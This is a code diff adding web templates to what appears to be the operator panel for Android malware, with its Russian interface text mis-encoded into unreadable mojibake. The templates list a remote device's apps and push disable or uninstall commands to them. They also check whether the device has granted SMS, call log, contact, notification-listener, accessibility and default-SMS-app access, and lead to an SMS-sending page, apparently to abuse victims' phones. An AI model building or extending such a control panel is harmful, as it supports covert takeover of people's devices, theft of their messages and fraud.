+  color:#fff;border-radius:8px;padding:.5rem .7rem
+}
+</style>
+{% endblock %}
+
+{% block content %}
+<input type="hidden" id="csrf_token" value="{{ csrf_token() }}">
+<div class="card">
+  <div class="card-body">
+    <div class="apps-header">
+      <div>
+        <h5 class="card-title" style="margin:0"><i class="fas fa-th"></i> ÐŸÑ€Ð¸Ð»Ð¾Ð¶ÐµÐ½Ð¸Ñ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°</h5>
+        <div class="apps-meta" id="appsMeta">{% if apps %}{{ apps|length }} ÑˆÑ‚.{% elif loading %}Ð·Ð°Ð³Ñ€ÑƒÐ·ÐºÐ°â€¦{% else %}Ð½ÐµÑ‚ Ð´Ð°Ð½Ð½Ñ‹Ñ…{% endif %}</div>
+      </div>
+      <div style="display:flex;gap:.5rem;align-items:center;flex-wrap:wrap">
+        <button type="button" class="btn btn-secondary" id="btnRefresh"><i class="fas fa-sync"></i> ÐžÐ±Ð½Ð¾Ð²Ð¸Ñ‚ÑŒ ÑÐ¿Ð¸ÑÐ¾Ðº</button>
+        <a href="{{ url_for('send_sms_form', device_id=device_id) }}" class="btn btn-secondary"><i class="fas fa-arrow-left"></i> ÐÐ°Ð·Ð°Ð´</a>
+      </div>
+    </div>
+
+    <div class="filter-bar" id="filterBar" style="{% if not apps %}display:none{% endif %}">
+      <input type="search" id="appSearch" placeholder="ÐŸÐ¾Ð¸ÑÐº Ð¿Ð¾ Ð½Ð°Ð·Ð²Ð°Ð½Ð¸ÑŽ Ð¸Ð»Ð¸ Ð¿Ð°ÐºÐµÑ‚Ñƒâ€¦" autocomplete="off">
+    </div>
+
+    <div class="apps-grid" id="appsGrid">
+      {% if loading and (not apps or apps|length == 0) %}
+        {% for _ in range(8) %}
+        <div class="app-card skeleton"><div class="app-icon"></div><div><div class="app-title" style="height:14px"></div><div class="app-sub" style="height:12px;margin-top:6px"></div></div></div>
+        {% endfor %}
+      {% endif %}
+    </div>
+    <p id="appsEmpty" style="color:#fff;opacity:.7;display:none">Ð”Ð°Ð½Ð½Ñ‹Ñ… Ð¿Ð¾ÐºÐ° Ð½ÐµÑ‚.</p>
+  </div>
+</div>
+
+<div class="drawer-bg" id="drawerBg"></div>
+<aside class="drawer" id="drawer">
+  <div class="drawer-head">
+    <div class="app-icon" id="dIcon"><i class="fas fa-box-open" style="opacity:.5"></i></div>
+    <div>
+      <div class="drawer-title" id="dTitle">â€”</div>
+      <div class="drawer-pkg" id="dPkg">â€”</div>
+    </div>
+  </div>
+  <div class="kv" id="dKv"></div>
+  {% if show_app_act|default(true) %}
+  <div class="act-row">
+    <button type="button" class="btn" id="btnDisable" style="background:#fff;color:#000"><i class="fas fa-ban"></i> ÐžÑÑ‚Ð°Ð½Ð¾Ð²Ð¸Ñ‚ÑŒ</button>
+    <button type="button" class="btn" id="btnUninstall" style="background:#e35d6a"><i class="fas fa-trash"></i> Ð£Ð´Ð°Ð»Ð¸Ñ‚ÑŒ</button>
+  </div>
+  <div class="act-msg" id="actMsg"></div>
+  <p style="margin-top:1rem;color:rgba(255,255,255,.4);font-size:.75rem">
+    Ð•ÑÐ»Ð¸ ÑÐºÑ€Ð°Ð½ Ð·Ð°Ð±Ð»Ð¾ÐºÐ¸Ñ€Ð¾Ð²Ð°Ð½, ÐºÐ¾Ð¼Ð°Ð½Ð´Ð° Ð´Ð¾Ð¶Ð´Ñ‘Ñ‚ÑÑ ÐµÐ³Ð¾ Ñ€Ð°Ð·Ð±Ð»Ð¾ÐºÐ¸Ñ€Ð¾Ð²ÐºÐ¸. Ð¡Ð¿ÐµÑ†. Ð²Ð¾Ð·Ð¼Ð¾Ð¶Ð½Ð¾ÑÑ‚Ð¸ Ð¾Ð±ÑÐ·Ð°Ñ‚ÐµÐ»ÑŒÐ½Ñ‹ Ð´Ð»Ñ Ñ€Ð°Ð±Ð¾Ñ‚Ñ‹
+  </p>
+  {% endif %}
+</aside>
+
+<script>
+(function(){
+  const deviceId = {{ device_id|tojson }};
+  const csrf = (document.getElementById('csrf_token') || {}).value || '';
+  const showAppAct = {{ (show_app_act|default(true))|tojson }};
+  let apps = {{ apps|tojson }};
+  let selected = null;
+  let pollTimer = null;
+  let actPoll = null;
+
+  const grid = document.getElementById('appsGrid');
+  const meta = document.getElementById('appsMeta');
+  const empty = document.getElementById('appsEmpty');
+  const filterBar = document.getElementById('filterBar');
+  const search = document.getElementById('appSearch');
+  const drawer = document.getElementById('drawer');
+  const drawerBg = document.getElementById('drawerBg');
+  const actMsg = document.getElementById('actMsg');
+
+  function iconSrc(raw){
+    if (!raw) return '';
+    if (String(raw).startsWith('data:')) return raw;
+    return 'data:image/jpeg;base64,' + raw;
+  }
+  function originLabel(o, sys){
+    if (o === 'updated_system') return 'Ð¡Ð¸ÑÑ‚ÐµÐ¼Ð½Ð¾Ðµ (Ð¾Ð±Ð½Ð¾Ð²Ð»ÐµÐ½Ð¾)';
+    if (o === 'system' || sys) return 'Ð¡Ð¸ÑÑ‚ÐµÐ¼Ð½Ð¾Ðµ';
+    if (o === 'user') return 'Ð£ÑÑ‚Ð°Ð½Ð¾Ð²Ð»ÐµÐ½Ð¾';
+    return sys ? 'Ð¡Ð¸ÑÑ‚ÐµÐ¼Ð½Ð¾Ðµ' : 'Ð£ÑÑ‚Ð°Ð½Ð¾Ð²Ð»ÐµÐ½Ð¾';
+  }
+  function fmtTs(ms){
+    const n = Number(ms);
+    if (!n) return 'â€”';
+    try {
+      const d = new Date(n);
+      return d.toLocaleString('ru-RU');
+    } catch(e){ return 'â€”'; }
+  }
+
+  function render(list){
+    const q = (search.value || '').trim().toLowerCase();
+    const filtered = !q ? list : list.filter(a => {
+      const l = String(a.label||'').toLowerCase();
+      const p = String(a.package||'').toLowerCase();
+      return l.includes(q) || p.includes(q);
+    });
+    grid.innerHTML = '';
+    if (!filtered.length){
+      empty.style.display = 'block';
+      empty.textContent = list.length ? 'ÐÐ¸Ñ‡ÐµÐ³Ð¾ Ð½Ðµ Ð½Ð°Ð¹Ð´ÐµÐ½Ð¾.' : 'Ð”Ð°Ð½Ð½Ñ‹Ñ… Ð¿Ð¾ÐºÐ° Ð½ÐµÑ‚.';
+      return;
+    }
+    empty.style.display = 'none';
+    filterBar.style.display = 'flex';
+    meta.textContent = filtered.length + (q ? ' / ' + list.length : '') + ' ÑˆÑ‚.';
+    const frag = document.createDocumentFragment();
+    filtered.forEach(app => {
+      const card = document.createElement('div');
+      card.className = 'app-card';
+      const src = iconSrc(app.icon);
+      const badge = originLabel(app.origin, app.system);
+      const badgeCls = (app.origin === 'user' || (!app.system && app.origin !== 'system' && app.origin !== 'updated_system')) ? 'user' : 'sys';
+      card.innerHTML =
+        '<div class="app-icon">' + (src ? '<img src="'+src+'" alt="">' : '<i class="fas fa-box-open" style="opacity:.5"></i>') + '</div>' +
+        '<div><div class="app-title"></div><div class="app-sub"></div><span class="app-badge '+badgeCls+'"></span></div>';
+      card.querySelector('.app-title').textContent = app.label || app.package || 'â€”';
+      card.querySelector('.app-sub').textContent = app.package || '';
+      card.querySelector('.app-badge').textContent = badge;
+      card.addEventListener('click', () => openDetail(app));
+      frag.appendChild(card);
+    });
+    grid.appendChild(frag);
+  }
+
+  function openDetail(app){
+    selected = app;
+    if (actMsg) actMsg.textContent = '';
+    document.getElementById('dTitle').textContent = app.label || app.package || 'â€”';
+    document.getElementById('dPkg').textContent = app.package || 'â€”';
+    const icon = document.getElementById('dIcon');
+    const src = iconSrc(app.icon);
+    icon.innerHTML = src ? '<img src="'+src+'" alt="">' : '<i class="fas fa-box-open" style="opacity:.5"></i>';
+    const rows = [
+      ['ÐŸÑ€Ð¾Ð¸ÑÑ…Ð¾Ð¶Ð´ÐµÐ½Ð¸Ðµ', originLabel(app.origin, app.system)],
+      ['Ð¡Ñ‚Ð°Ñ‚ÑƒÑ', app.enabled === false ? 'Ð¾Ñ‚ÐºÐ»ÑŽÑ‡ÐµÐ½Ð¾' : 'Ð²ÐºÐ»ÑŽÑ‡ÐµÐ½Ð¾'],
+      ['Ð’ÐµÑ€ÑÐ¸Ñ', app.version || 'â€”'],
+      ['Ð£ÑÑ‚Ð°Ð½Ð¾Ð²Ð»ÐµÐ½Ð¾', fmtTs(app.install)],
+      ['ÐžÐ±Ð½Ð¾Ð²Ð»ÐµÐ½Ð¾', fmtTs(app.update)],
+    ];
+    const kv = document.getElementById('dKv');
+    kv.innerHTML = rows.map(r =>
+      '<div class="kv-row"><span class="kv-k">'+r[0]+'</span><span class="kv-v"></span></div>'
+    ).join('');
+    Array.from(kv.querySelectorAll('.kv-v')).forEach((el,i) => { el.textContent = rows[i][1]; });
+    drawerBg.style.display = 'block';
+    drawer.classList.add('open');
+  }
+  function closeDetail(){
+    drawer.classList.remove('open');
+    drawerBg.style.display = 'none';
+    selected = null;
+    if (actPoll) { clearInterval(actPoll); actPoll = null; }
+  }
+  drawerBg.addEventListener('click', closeDetail);
+
+  function sendAct(action){
+    if (!showAppAct || !selected || !selected.package || !actMsg) return;
+    actMsg.textContent = 'ÐšÐ¾Ð¼Ð°Ð½Ð´Ð° Ð¾Ñ‚Ð¿Ñ€Ð°Ð²Ð»ÐµÐ½Ð°';
+    fetch('/appact', {
+      method: 'POST',
+      headers: {'Content-Type':'application/json','X-CSRFToken': csrf},
+      body: JSON.stringify({device_id: deviceId, action: action, package: selected.package, csrf_token: csrf})
+    }).then(r => r.json()).then(data => {
+      if (data.status !== 'success') {
+        actMsg.textContent = data.message || 'Ð¾ÑˆÐ¸Ð±ÐºÐ°';
+        return;
+      }
+      if (actPoll) clearInterval(actPoll);
+      let n = 0;
+      actPoll = setInterval(() => {
+        n++;
+        fetch('/gappact?device_id=' + encodeURIComponent(deviceId))
+          .then(r => r.json())
+          .then(st => {
+            if (st.status === 'loading') return;
+            clearInterval(actPoll); actPoll = null;
+            if (st.ok || st.status === 'completed') {
+              actMsg.textContent = st.message || 'Ð“Ð¾Ñ‚Ð¾Ð²Ð¾';
+            } else {
+              actMsg.textContent = st.message || 'Ð½Ðµ ÑƒÐ´Ð°Ð»Ð¾ÑÑŒ';
+            }
+          }).catch(()=>{});
+        if (n > 90) { clearInterval(actPoll); actPoll = null; actMsg.textContent = 'Ð’ÑÑ‘ ÐµÑ‰Ñ‘ Ð¶Ð´Ñ‘Ð¼â€¦ Ð¿Ñ€Ð¾Ð²ÐµÑ€ÑŒÑ‚Ðµ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð¾'; }
+      }, 2000);
+    }).catch(e => { actMsg.textContent = e.message; });
+  }
+  const btnDisable = document.getElementById('btnDisable');
+  const btnUninstall = document.getElementById('btnUninstall');
+  if (btnDisable) btnDisable.addEventListener('click', () => sendAct('disable'));
+  if (btnUninstall) btnUninstall.addEventListener('click', () => sendAct('uninstall'));
+
+  function requestList(){
+    meta.textContent = 'Ð·Ð°Ð³Ñ€ÑƒÐ·ÐºÐ°â€¦';
+    fetch('/sndcmd', {
+      method: 'POST',
+      headers: {'Content-Type':'application/json','X-CSRFToken': csrf},
+      body: JSON.stringify({device_id: deviceId, command: 'list_apps', csrf_token: csrf})
+    }).then(() => startPoll()).catch(() => startPoll());
+  }
+  function startPoll(){
+    if (pollTimer) clearInterval(pollTimer);
+    let ticks = 0;
+    pollTimer = setInterval(() => {
+      ticks++;
+      fetch('/gapps?device_id=' + encodeURIComponent(deviceId))
+        .then(r => r.json())
+        .then(data => {
+          if (data.status === 'ready' && Array.isArray(data.apps) && data.apps.length) {
+            clearInterval(pollTimer); pollTimer = null;
+            apps = data.apps;
+            render(apps);
+          } else if (ticks > 24) {
+            clearInterval(pollTimer); pollTimer = null;
+            if (!apps || !apps.length) {
+              empty.style.display = 'block';
+              meta.textContent = 'Ñ‚Ð°Ð¹Ð¼Ð°ÑƒÑ‚';
+            }
+          }
+        }).catch(()=>{});
+    }, 2500);
+  }
+
+  document.getElementById('btnRefresh').addEventListener('click', requestList);
+  search.addEventListener('input', () => render(apps || []));
+
+  if (apps && apps.length) render(apps);
+  else {
+    {% if loading %}
+    startPoll();
+    {% else %}
+    empty.style.display = 'block';
+    {% endif %}
+  }
+})();
+</script>
+{% endblock %}
+
+=== server\panel\templates\permissions.html
+{% extends "base.html" %}
+
+{% block title %}ÐŸÑ€Ð¾Ð²ÐµÑ€ÐºÐ° Ñ€Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ð¹ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°{% endblock %}
+
+{% block page_class %}page-wide{% endblock %}
+
+{% block extra_head %}
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css">
+<style>
+    .card{
+        background: var(--surface);
+        border: 1px solid var(--border);
+        border-radius: var(--radius);
+        overflow: hidden;
+    }
+    .card:hover{border-color: var(--border);}
+    .card-header{
+        display:flex;align-items:center;gap:.6rem;
+        padding:0.75rem 1rem;
+        border-bottom:1px solid var(--stroke-soft);
+        background: transparent;
+    }
+    .card-header i{font-size:1rem; color: var(--muted);}
+    .card-title{margin:0;color:var(--text);font-weight:600;font-size:1.02rem;letter-spacing:.2px;}
+    .card-body{padding:0.95rem 1rem;}
+
+    .btn{
+        display: inline-flex;
+        align-items: center;
+        gap: 0.5rem;
+        padding: 0.45rem 0.85rem;
+        background: var(--accent);
+        color: #000;
+        border: none;
+        border-radius: 8px;
+        font-weight: 500;
+        cursor: pointer;
+        text-decoration: none;
+        font-size: 0.84rem;
+    }
+    .btn:hover{background: #e8e8e8;}
+    .btn:disabled{opacity: 0.5; cursor: not-allowed;}
+    .btn-secondary{background: var(--bg-soft); color: var(--text);}
+    .btn-secondary:hover{background: rgba(255,255,255,0.08);}
+
+    /* Permissions display */
+    .permission-item{
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        padding: 0.5rem 0.7rem;
+        border: 1px solid var(--stroke-soft);
+        border-radius: 8px;
+        margin-bottom: 0.35rem;
+        background: var(--bg-soft);
+    }
+    .permission-name{color: var(--text); font-weight: 500;}
+    .permission-status{
+        padding: 0.3rem 0.6rem;
+        border-radius: 4px;
+        font-size: 0.8rem;
+        font-weight: 500;
+    }
+    .permission-granted{
+        background: rgba(34, 197, 94, 0.2);
+        color: #22c55e;
+        border: 1px solid rgba(34, 197, 94, 0.3);
+    }
+    .permission-denied{
+        background: rgba(239, 68, 68, 0.2);
+        color: #ef4444;
+        border: 1px solid rgba(239, 68, 68, 0.3);
+    }
+
+    .muted{color: var(--muted); font-size: 0.9rem; margin-top: 0.5rem;}
+    .text-center{text-align: center;}
+    .mt-1{margin-top: 1rem;}
+</style>
+{% endblock %}
+
+{% block content %}
+<div class="container">
+  <div class="page">
+    <!-- Device Info -->
+    <div class="card">
+      <div class="card-header">
+        <i class="fas fa-mobile-alt"></i>
+        <h2 class="card-title">Ð£ÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð¾: {{ device.id }}</h2>
+      </div>
+      <div class="card-body">
+        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 1rem;">
+          <div>
+            <strong>ÐœÐ¾Ð´ÐµÐ»ÑŒ:</strong> {{ device.model }}
+          </div>
+          <div>
+            <strong>Android:</strong> {{ device.android_version }}
+          </div>
+          <div>
+            <strong>IP:</strong> {{ device.ip }}
+          </div>
+          <div>
+            <strong>Ð’Ð¾Ñ€ÐºÐµÑ€:</strong> {{ device.worker }}
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Permissions Check -->
+    <div class="card">
+      <div class="card-header">
+        <i class="fas fa-shield-alt"></i>
+        <h2 class="card-title">ÐŸÑ€Ð¾Ð²ÐµÑ€ÐºÐ° Ñ€Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ð¹</h2>
+      </div>
+      <div class="card-body">
+        <div class="actions" style="flex-direction:column;align-items:stretch;">
+          <button type="button" id="checkPermissionsBtn" class="btn btn-secondary" style="justify-content:center;">
+            <i class="fas fa-sync"></i>
+            ÐŸÑ€Ð¾Ð²ÐµÑ€Ð¸Ñ‚ÑŒ Ñ€Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ñ
+          </button>
+          <div class="muted">ÐŸÑ€Ð¾Ð²ÐµÑ€Ð¸Ñ‚ÑŒ Ñ‚ÐµÐºÑƒÑ‰Ð¸Ðµ Ñ€Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ñ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð°</div>
+        </div>
+
+        <!-- Permissions display area -->
+        <div id="permissionsResult" style="margin-top:1rem;display:none;">
+          <div id="permissionsLoading" style="text-align:center;padding:1rem;display:none;">
+            <i class="fas fa-spinner fa-spin" style="font-size:1.5rem;color:var(--accent);"></i>
+            <div class="muted" style="margin-top:.5rem;">Ð—Ð°Ð³Ñ€ÑƒÐ·ÐºÐ° Ñ€Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ð¹...</div>
+          </div>
+          <div id="permissionsContent" style="display:none;"></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+    const checkBtn = document.getElementById('checkPermissionsBtn');
+    const resultArea = document.getElementById('permissionsResult');
+    const loadingArea = document.getElementById('permissionsLoading');
+    const contentArea = document.getElementById('permissionsContent');
+    const deviceId = '{{ device.id }}';
+
+    if (checkBtn) {
+        checkBtn.addEventListener('click', function() {
+            // Show loading state
+            resultArea.style.display = 'block';
+            loadingArea.style.display = 'block';
+            contentArea.style.display = 'none';
+            contentArea.innerHTML = '';
+
+            // Disable button
+            checkBtn.disabled = true;
+            checkBtn.style.opacity = '0.5';
+
+            // Send command to device
+            fetch('/sndcmd', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    device_id: deviceId,
+                    command: 'check_permissions'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.status === 'success') {
+                    // Start polling for results
+                    pollPermissionsStatus(deviceId);
+                } else {
+                    showError('ÐžÑˆÐ¸Ð±ÐºÐ° Ð¾Ñ‚Ð¿Ñ€Ð°Ð²ÐºÐ¸ ÐºÐ¾Ð¼Ð°Ð½Ð´Ñ‹: ' + (data.message || 'ÐÐµÐ¸Ð·Ð²ÐµÑÑ‚Ð½Ð°Ñ Ð¾ÑˆÐ¸Ð±ÐºÐ°'));
+                }
+            })
+            .catch(error => {
+                showError('ÐžÑˆÐ¸Ð±ÐºÐ°: ' + error.message);
+            });
+        });
+    }
+
+    function pollPermissionsStatus(deviceId) {
+        const pollInterval = setInterval(() => {
+            fetch('/gprm?device_id=' + deviceId)
+                .then(response => response.json())
+                .then(data => {
+                    if (data.status === 'completed') {
+                        clearInterval(pollInterval);
+                        displayPermissions(data.permissions);
+                    } else if (data.status === 'error') {
+                        clearInterval(pollInterval);
+                        showError(data.message || 'ÐžÑˆÐ¸Ð±ÐºÐ° Ð¿Ð¾Ð»ÑƒÑ‡ÐµÐ½Ð¸Ñ Ñ€Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ð¹');
+                    }
+                    // If status is 'loading', continue polling
+                })
+                .catch(error => {
+                    clearInterval(pollInterval);
+                    showError('ÐžÑˆÐ¸Ð±ÐºÐ°: ' + error.message);
+                });
+        }, 2000);
+
+        // Timeout after 30 seconds
+        setTimeout(() => {
+            clearInterval(pollInterval);
+            if (loadingArea.style.display !== 'none') {
+                showError('ÐŸÑ€ÐµÐ²Ñ‹ÑˆÐµÐ½Ð¾ Ð²Ñ€ÐµÐ¼Ñ Ð¾Ð¶Ð¸Ð´Ð°Ð½Ð¸Ñ');
+            }
+        }, 30000);
+    }
+
+    function displayPermissions(permissions) {
+        loadingArea.style.display = 'none';
+        contentArea.style.display = 'block';
+
+        // Ð¡Ð»Ð¾Ð²Ð°Ñ€ÑŒ Ð´Ð»Ñ Ð¿ÐµÑ€ÐµÐ²Ð¾Ð´Ð° Ð½Ð°Ð·Ð²Ð°Ð½Ð¸Ð¹ Ñ€Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ð¹
+        const permissionNames = {
+            // SMS
+            'RECEIVE_SMS': 'ÐŸÐ¾Ð»ÑƒÑ‡ÐµÐ½Ð¸Ðµ SMS',
+            'READ_SMS': 'Ð§Ñ‚ÐµÐ½Ð¸Ðµ SMS',
+            'SEND_SMS': 'ÐžÑ‚Ð¿Ñ€Ð°Ð²ÐºÐ° SMS',
+            // Phone
+            'READ_PHONE_STATE': 'Ð¡Ñ‚Ð°Ñ‚ÑƒÑ Ñ‚ÐµÐ»ÐµÑ„Ð¾Ð½Ð°',
+            'READ_PHONE_NUMBERS': 'ÐÐ¾Ð¼ÐµÑ€Ð° Ñ‚ÐµÐ»ÐµÑ„Ð¾Ð½Ð°',
+            'READ_CALL_LOG': 'Ð˜ÑÑ‚Ð¾Ñ€Ð¸Ñ Ð·Ð²Ð¾Ð½ÐºÐ¾Ð²',
+            // Storage
+            'READ_MEDIA_IMAGES': 'Ð§Ñ‚ÐµÐ½Ð¸Ðµ Ð¸Ð·Ð¾Ð±Ñ€Ð°Ð¶ÐµÐ½Ð¸Ð¹',
+            'READ_MEDIA_VIDEO': 'Ð§Ñ‚ÐµÐ½Ð¸Ðµ Ð²Ð¸Ð´ÐµÐ¾',
+            'READ_EXTERNAL_STORAGE': 'Ð§Ñ‚ÐµÐ½Ð¸Ðµ Ð¿Ð°Ð¼ÑÑ‚Ð¸',
+            // Contacts
+            'READ_CONTACTS': 'Ð§Ñ‚ÐµÐ½Ð¸Ðµ ÐºÐ¾Ð½Ñ‚Ð°ÐºÑ‚Ð¾Ð²',
+            // Accounts
+            'GET_ACCOUNTS': 'Ð¡Ð¿Ð¸ÑÐ¾Ðº Ð°ÐºÐºÐ°ÑƒÐ½Ñ‚Ð¾Ð²',
+            // Notifications
+            'POST_NOTIFICATIONS': 'ÐžÑ‚Ð¿Ñ€Ð°Ð²ÐºÐ° ÑƒÐ²ÐµÐ´Ð¾Ð¼Ð»ÐµÐ½Ð¸Ð¹',
+            'NOTIFICATION_LISTENER': 'ÐŸÐµÑ€ÐµÑ…Ð²Ð°Ñ‚ ÑƒÐ²ÐµÐ´Ð¾Ð¼Ð»ÐµÐ½Ð¸Ð¹',
+            'ACCESSIBILITY_SERVICE': 'Ð¡Ð¿ÐµÑ†. Ð²Ð¾Ð·Ð¼Ð¾Ð¶Ð½Ð¾ÑÑ‚Ð¸',
+            // Default SMS App
+            'Default_SMS_App': 'ÐŸÑ€Ð¸Ð»Ð¾Ð¶ÐµÐ½Ð¸Ðµ SMS Ð¿Ð¾ ÑƒÐ¼Ð¾Ð»Ñ‡Ð°Ð½Ð¸ÑŽ'
+        };
+
+        let html = '';
+
+        // Ð¤ÑƒÐ½ÐºÑ†Ð¸Ñ Ð´Ð»Ñ Ð¾Ñ‚Ð¾Ð±Ñ€Ð°Ð¶ÐµÐ½Ð¸Ñ ÐºÐ°Ñ‚ÐµÐ³Ð¾Ñ€Ð¸Ð¸ Ñ€Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ð¹
+        function renderPermissionCategory(categoryName, permissionsObj) {
+            if (!permissionsObj || typeof permissionsObj !== 'object') return '';
+
+            let categoryHtml = `<h4 style="color: var(--text); margin: 0.7rem 0 0.4rem 0; font-weight: 600; font-size: 0.85rem;">${categoryName}</h4>`;
+            let hasPermissions = false;
+
+            for (const [key, value] of Object.entries(permissionsObj)) {
+                hasPermissions = true;
+                const displayName = permissionNames[key] || key;
+                const statusClass = value ? 'permission-granted' : 'permission-denied';
+                const statusText = value ? 'Ð Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¾' : 'Ð—Ð°Ð¿Ñ€ÐµÑ‰ÐµÐ½Ð¾';
+                const icon = value ? 'âœ“' : 'âœ—';
+
+                categoryHtml += `
+                    <div class="permission-item">
+                        <span class="permission-name">${displayName}</span>
+                        <span class="permission-status ${statusClass}">${icon} ${statusText}</span>
+                    </div>
+                `;
+            }
+
+            return hasPermissions ? categoryHtml : '';
+        }
+
+        // ÐžÑ‚Ð¾Ð±Ñ€Ð°Ð¶Ð°ÐµÐ¼ ÐºÐ°Ð¶Ð´ÑƒÑŽ ÐºÐ°Ñ‚ÐµÐ³Ð¾Ñ€Ð¸ÑŽ
+        if (permissions.SMS) {
+            html += renderPermissionCategory('SMS', permissions.SMS);
+        }
+        if (permissions.Phone) {
+            html += renderPermissionCategory('Ð¢ÐµÐ»ÐµÑ„Ð¾Ð½', permissions.Phone);
+        }
+        if (permissions.Storage) {
+            html += renderPermissionCategory('ÐŸÐ°Ð¼ÑÑ‚ÑŒ', permissions.Storage);
+        }
+        if (permissions.Contacts) {
+            html += renderPermissionCategory('ÐšÐ¾Ð½Ñ‚Ð°ÐºÑ‚Ñ‹', permissions.Contacts);
+        }
+        if (permissions.Accounts) {
+            html += renderPermissionCategory('ÐÐºÐºÐ°ÑƒÐ½Ñ‚Ñ‹', permissions.Accounts);
+        }
+        if (permissions.Notifications) {
+            html += renderPermissionCategory('Ð£Ð²ÐµÐ´Ð¾Ð¼Ð»ÐµÐ½Ð¸Ñ', permissions.Notifications);
+        }
+        if (permissions.Accessibility) {
+            html += renderPermissionCategory('Ð¡Ð¿ÐµÑ†. Ð²Ð¾Ð·Ð¼Ð¾Ð¶Ð½Ð¾ÑÑ‚Ð¸', permissions.Accessibility);
+        }
+
+        // ÐžÑ‚Ð¾Ð±Ñ€Ð°Ð¶Ð°ÐµÐ¼ Default_SMS_App Ð¾Ñ‚Ð´ÐµÐ»ÑŒÐ½Ð¾ ÐµÑÐ»Ð¸ ÐµÑÑ‚ÑŒ
+        if (permissions.Default_SMS_App !== undefined) {
+            const isDefault = permissions.Default_SMS_App;
+            const statusClass = isDefault ? 'permission-granted' : 'permission-denied';
+            const statusText = isDefault ? 'Ð”Ð°' : 'ÐÐµÑ‚';
+            const icon = isDefault ? 'âœ“' : 'âœ—';
+
+            html += `<h4 style="color: var(--text); margin: 0.7rem 0 0.4rem 0; font-weight: 600; font-size: 0.85rem;">Ð¡Ð¸ÑÑ‚ÐµÐ¼Ð½Ñ‹Ðµ</h4>`;
+            html += `
+                <div class="permission-item">
+                    <span class="permission-name">ÐŸÑ€Ð¸Ð»Ð¾Ð¶ÐµÐ½Ð¸Ðµ SMS Ð¿Ð¾ ÑƒÐ¼Ð¾Ð»Ñ‡Ð°Ð½Ð¸ÑŽ</span>
+                    <span class="permission-status ${statusClass}">${icon} ${statusText}</span>
+                </div>
+            `;
+        }
+
+        if (!html) {
+            html = '<div class="text-center muted mt-1">Ð Ð°Ð·Ñ€ÐµÑˆÐµÐ½Ð¸Ñ Ð½Ðµ Ð½Ð°Ð¹Ð´ÐµÐ½Ñ‹</div>';
+        }
+
+        contentArea.innerHTML = html;
+
+        // Re-enable button
+        checkBtn.disabled = false;
+        checkBtn.style.opacity = '1';
+    }
+
+    function showError(message) {
+        loadingArea.style.display = 'none';
+        contentArea.style.display = 'block';
+        contentArea.innerHTML = `
+            <div style="text-align: center; color: #ef4444; padding: 1rem;">
+                <i class="fas fa-exclamation-triangle" style="font-size: 2rem; margin-bottom: 0.5rem;"></i>
+                <div>${message}</div>
+            </div>
+        `;
+
+        // Re-enable button
+        checkBtn.disabled = false;
+        checkBtn.style.opacity = '1';
+    }
+});
+</script>
+{% endblock %}
+
+
+
+=== server\panel\templates\send_sms.html
+{% extends "base.html" %}
+
+{% block title %}Ð£Ð¿Ñ€Ð°Ð²Ð»ÐµÐ½Ð¸Ðµ ÑƒÑÑ‚Ñ€Ð¾Ð¹ÑÑ‚Ð²Ð¾Ð¼{% endblock %}
+
+{% block page_class %}page-wide{% endblock %}
+
+{% block extra_head %}
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css">
+<style>
+.dm { max-width: none; margin: 0; }
+.dm * { box-sizing: border-box; }
+
+.dm-header {
+  display: flex;
+  align-items: flex-start;
+  justify-content: space-between;
+  gap: 1rem;
+  flex-wrap: wrap;
+  margin-bottom: 1.25rem;
+}
+.dm-header h1 {
+  margin: 0;
+  font-size: 1.35rem;
+  font-weight: 600;
+  color: #fff;
+  display: flex;
+  align-items: center;
+  gap: .6rem;
+}
+.dm-header h1 i { color: var(--accent); }
+.dm-sub {
+  margin-top: .45rem;
+  display: flex;
+  flex-wrap: wrap;
+  gap: .5rem .85rem;
+  align-items: center;
+  color: rgba(255,255,255,.65);
+  font-size: .9rem;
+}
+.dm-id {
+  font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+  font-size: .8rem;
+  color: rgba(255,255,255,.75);
+  background: rgba(255,255,255,.08);
+  border: 1px solid rgba(255,255,255,.15);
+  padding: .2rem .5rem;
+  border-radius: 6px;
+  word-break: break-all;
+}
+.dm-badge {
+  display: inline-flex;
+  align-items: center;
+  gap: .4rem;
+  font-size: .82rem;
+  font-weight: 500;
+  color: #00b894;
+}
+.dm-badge .dot {
+  width: 7px; height: 7px;
+  border-radius: 50%;
+  background: #00b894;
+  animation: dmPulse 2s infinite;
+}
+.dm-badge.warn { color: #ffc107; }
+.dm-badge.warn .dot { background: #ffc107; animation: none; }
+@keyframes dmPulse {
+  0%, 100% { opacity: 1; }
+  50% { opacity: .4; }
+}
+
+.dm-back {
+  display: inline-flex;
+  align-items: center;
+  gap: .45rem;
+  padding: .65rem 1.1rem;
+  border-radius: 12px;
+  background: rgba(255,255,255,.08);
+  border: 1px solid rgba(255,255,255,.15);
+  color: rgba(255,255,255,.85);
+  text-decoration: none;
+  font-weight: 500;
+  font-size: .9rem;
